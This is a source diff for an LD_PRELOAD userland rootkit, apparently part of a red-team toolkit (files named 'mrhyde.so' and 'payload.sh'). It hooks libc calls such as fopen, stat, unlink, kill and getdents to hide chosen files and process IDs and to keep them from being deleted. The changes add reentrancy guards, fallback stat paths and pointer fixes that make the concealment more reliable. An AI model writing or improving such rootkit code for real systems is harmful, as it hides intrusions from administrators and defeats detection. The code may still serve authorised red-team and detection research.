@@ -30,6 +30,10 @@
 #include <wchar.h>
 #include <locale.h>
 
+#ifndef _STAT_VER
+#define _STAT_VER 0
+#endif
+
 #define HIDDEN_DIR "lazyown_atomic_test"
 #define HIDDEN_FILE "mrhyde.so"
 #define HIDDEN_FILE1 "payload.sh"
@@ -74,47 +78,54 @@ char *hide_files[MAX_HIDE_PIDS] = {
     "PLEASESUBSCRIBE"
 };
 
+static int loading_hidden_lists = 0;
+
 void load_hidden_pids() {
-    FILE *file = fopen(PID_FILE_PATH, "r");
-    if (!file) {
-        perror("Error opening PID file");
+    if (loading_hidden_lists) {
         return;
     }
-
-    char buffer[256];
-    int index = 14; 
-    while (fgets(buffer, sizeof(buffer), file)) {
-        char *pid = strtok(buffer, ",\"\n");
-        while (pid && index < MAX_HIDE_PIDS) {
-            hide_pids[index++] = strdup(pid);
-            pid = strtok(NULL, ",\"\n");
+    loading_hidden_lists = 1;
+    FILE *file = fopen(PID_FILE_PATH, "r");
+    if (file) {
+        char buffer[256];
+        int index = 14;
+        while (fgets(buffer, sizeof(buffer), file)) {
+            char *pid = strtok(buffer, ",\"\n");
+            while (pid && index < MAX_HIDE_PIDS) {
+                hide_pids[index++] = strdup(pid);
+                pid = strtok(NULL, ",\"\n");
+            }
         }
+        fclose(file);
     }
-
-    fclose(file);
+    loading_hidden_lists = 0;
 }
 
 void load_hidden_files() {
-    FILE *file = fopen(FILE_HIDE_PATH, "r");
-    if (!file) {
-        perror("Error opening FILE hide file");
+    if (loading_hidden_lists) {
         return;
     }
-
-    char buffer[256];
-    int index = 4; 
-    while (fgets(buffer, sizeof(buffer), file)) {
-        char *filename = strtok(buffer, ",\"\n");
-        while (filename && index < MAX_HIDE_PIDS) {
-            hide_files[index++] = strdup(filename);
-            filename = strtok(NULL, ",\"\n");
+    loading_hidden_lists = 1;
+    FILE *file = fopen(FILE_HIDE_PATH, "r");
+    if (file) {
+        char buffer[256];
+        int index = 4;
+        while (fgets(buffer, sizeof(buffer), file)) {
+            char *filename = strtok(buffer, ",\"\n");
+            while (filename && index < MAX_HIDE_PIDS) {
+                hide_files[index++] = strdup(filename);
+                filename = strtok(NULL, ",\"\n");
+            }
         }
+        fclose(file);
     }
-
-    fclose(file);
+    loading_hidden_lists = 0;
 }
 
 int unlink(const char *pathname) {
+    load_hidden_pids();
+    load_hidden_files();
+
     static orig_unlink_f_type orig_unlink = NULL;
     if (!orig_unlink) {
         orig_unlink = (orig_unlink_f_type)dlsym(RTLD_NEXT, "unlink");
@@ -147,6 +158,9 @@ int kill(pid_t pid, int sig) {
 }
 
 int remove(const char *pathname) {
+    load_hidden_pids();
+    load_hidden_files();
+
     static orig_remove_f_type orig_remove = NULL;
     if (!orig_remove) {
         orig_remove = (orig_remove_f_type)dlsym(RTLD_NEXT, "remove");
@@ -159,6 +173,9 @@ int remove(const char *pathname) {
 }
 
 int unlinkat(int dirfd, const char *pathname, int flags) {
+    load_hidden_pids();
+    load_hidden_files();
+
     static orig_unlinkat_f_type orig_unlinkat = NULL;
     if (!orig_unlinkat) {
         orig_unlinkat = (orig_unlinkat_f_type)dlsym(RTLD_NEXT, "unlinkat");
@@ -181,16 +198,29 @@ int unlinkat(int dirfd, const char *pathname, int flags) {
 
 char* get_username_from_pid(pid_t pid) {
     char path[30];
-    struct stat sb;
-    uid_t uid;
+    char line[256];
+    uid_t uid = (uid_t)-1;
     struct passwd *pw;
+    FILE *status;
 
-    snprintf(path, sizeof(path), "/proc/%d", pid);
-    if (stat(path, &sb) == -1) {
+    snprintf(path, sizeof(path), "/proc/%d/status", pid);
+    status = fopen(path, "r");
+    if (!status) {
         return NULL;
     }
-
-    uid = sb.st_uid;
+    while (fgets(line, sizeof(line), status)) {
+        unsigned int real_uid = 0;
+        if (strncmp(line, "Uid:", 4) == 0) {
+            if (sscanf(line + 4, "%u", &real_uid) == 1) {
+                uid = (uid_t)real_uid;
+            }
+            break;
+        }
+    }
+    fclose(status);
+    if (uid == (uid_t)-1) {
+        return NULL;
+    }
     pw = getpwuid(uid);
     if (pw) {
         return pw->pw_name;
@@ -286,8 +316,15 @@ struct dirent* readdir(DIR* dirp) {
 FILE *(*orig_fopen)(const char *pathname, const char *mode);
 FILE *fopen(const char *pathname, const char *mode)
 {
+    load_hidden_pids();
+    load_hidden_files();
+
     if (!orig_fopen)
         orig_fopen = dlsym(RTLD_NEXT, "fopen");
+    if (!orig_fopen) {
+        errno = ENOSYS;
+        return NULL;
+    }
 
     int needsToReturn = 0;
 
@@ -330,6 +367,9 @@ FILE *fopen(const char *pathname, const char *mode)
 int (*orig_open)(const char *pathname, int flags, mode_t mode);
 int my_open(const char *pathname, int flags, mode_t mode)
 {
+    load_hidden_pids();
+    load_hidden_files();
+
     if (!orig_open)
         orig_open = dlsym(RTLD_NEXT, "open");
 
@@ -374,6 +414,9 @@ int my_open(const char *pathname, int flags, mode_t mode)
 int (*orig_openat)(int dirfd, const char *pathname, int flags, mode_t mode);
 int my_openat(int dirfd, const char *pathname, int flags, mode_t mode)
 {
+    load_hidden_pids();
+    load_hidden_files();
+
     if (!orig_openat)
         orig_openat = dlsym(RTLD_NEXT, "openat");
 
@@ -418,6 +461,9 @@ int my_openat(int dirfd, const char *pathname, int flags, mode_t mode)
 int (*orig_stat)(const char *pathname, struct stat *statbuf);
 int stat(const char *pathname, struct stat *statbuf)
 {
+    load_hidden_pids();
+    load_hidden_files();
+
     if (!orig_stat)
         orig_stat = dlsym(RTLD_NEXT, "stat");
 
@@ -456,12 +502,23 @@ int stat(const char *pathname, struct stat *statbuf)
         return -1;
     }
 
-    return orig_stat(pathname, statbuf);
+    if (orig_stat) {
+        return orig_stat(pathname, statbuf);
+    }
+    int (*xstat_fn)(int, const char *, struct stat *) = dlsym(RTLD_NEXT, "__xstat");
+    if (xstat_fn) {
+        return xstat_fn(_STAT_VER, pathname, statbuf);
+    }
+    errno = ENOSYS;
+    return -1;
 }
 
 int (*orig_lstat)(const char *pathname, struct stat *statbuf);
 int lstat(const char *pathname, struct stat *statbuf)
 {
+    load_hidden_pids();
+    load_hidden_files();
+
     if (!orig_lstat)
         orig_lstat = dlsym(RTLD_NEXT, "lstat");
 
@@ -500,12 +557,23 @@ int lstat(const char *pathname, struct stat *statbuf)
         return -1;
     }
 
-    return orig_lstat(pathname, statbuf);
+    if (orig_lstat) {
+        return orig_lstat(pathname, statbuf);
+    }
+    int (*lxstat_fn)(int, const char *, struct stat *) = dlsym(RTLD_NEXT, "__lxstat");
+    if (lxstat_fn) {
+        return lxstat_fn(_STAT_VER, pathname, statbuf);
+    }
+    errno = ENOSYS;
+    return -1;
 }
 
 int (*orig_fstat)(int fd, struct stat *statbuf);
 int fstat(int fd, struct stat *statbuf)
 {
+    load_hidden_pids();
+    load_hidden_files();
+
     if (!orig_fstat)
         orig_fstat = dlsym(RTLD_NEXT, "fstat");
 
@@ -546,7 +614,15 @@ int fstat(int fd, struct stat *statbuf)
         return -1;
     }
 
-    return orig_fstat(fd, statbuf);
+    if (orig_fstat) {
+        return orig_fstat(fd, statbuf);
+    }
+    int (*fxstat_fn)(int, int, struct stat *) = dlsym(RTLD_NEXT, "__fxstat");
+    if (fxstat_fn) {
+        return fxstat_fn(_STAT_VER, fd, statbuf);
+    }
+    errno = ENOSYS;
+    return -1;
 }
 
 struct linux_dirent64 {
@@ -562,6 +638,10 @@ int getdents(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count)
 {
     if (!orig_getdents)
         orig_getdents = dlsym(RTLD_NEXT, "getdents");
+    if (!orig_getdents) {
+        errno = ENOSYS;
+        return -1;
+    }
 
     int nread = orig_getdents(fd, dirp, count);
     if (nread == -1) {
@@ -607,7 +687,7 @@ int getdents(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count)
         }
 
         if (needsToReturn) {
-            memmove(dirp + offset, dirp + offset + dir->d_reclen, nread - (offset + dir->d_reclen));
+            memmove((char *)dirp + offset, (char *)dirp + offset + dir->d_reclen, nread - (offset + dir->d_reclen));
             nread -= dir->d_reclen;
             continue;
         }
@@ -618,13 +698,17 @@ int getdents(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count)
     return nread;
 }
 
-int (*orig_getdents64)(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count);
-int getdents64(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count)
+ssize_t (*orig_getdents64)(int fd, void *dirp, size_t count);
+ssize_t getdents64(int fd, void *dirp, size_t count)
 {
     if (!orig_getdents64)
         orig_getdents64 = dlsym(RTLD_NEXT, "getdents64");
+    if (!orig_getdents64) {
+        errno = ENOSYS;
+        return -1;
+    }
 
-    int nread = orig_getdents64(fd, dirp, count);
+    ssize_t nread = orig_getdents64(fd, dirp, count);
     if (nread == -1) {
         return -1;
     }
@@ -668,7 +752,7 @@ int getdents64(unsigned int fd, struct linux_dirent64 *dirp, unsigned int count)
         }
 
         if (needsToReturn) {
-            memmove(dirp + offset, dirp + offset + dir->d_reclen, nread - (offset + dir->d_reclen));
+            memmove((char *)dirp + offset, (char *)dirp + offset + dir->d_reclen, nread - (offset + dir->d_reclen));
             nread -= dir->d_reclen;
             continue;
         }
